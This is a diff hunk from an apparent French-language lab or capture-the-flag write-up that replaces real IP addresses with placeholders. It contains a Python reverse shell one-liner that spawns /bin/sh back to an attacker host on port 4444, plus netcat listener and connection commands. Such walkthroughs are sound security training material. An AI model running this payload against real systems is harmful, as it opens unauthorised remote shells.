@@ -49,11 +49,11 @@ nc -lvnp 4444
 
 ```bash
 # Connexion au service et envoi du payload
-nc 10.129.146.247 8000
+nc <IP_CIBLE> 8000
 ```
 
 ```python
-import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.143.173",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"])
+import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((<IP_ATTAQUANT>,4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"])
 ```
 
 Le code est évalué côté serveur, la connexion arrive sur le listener :
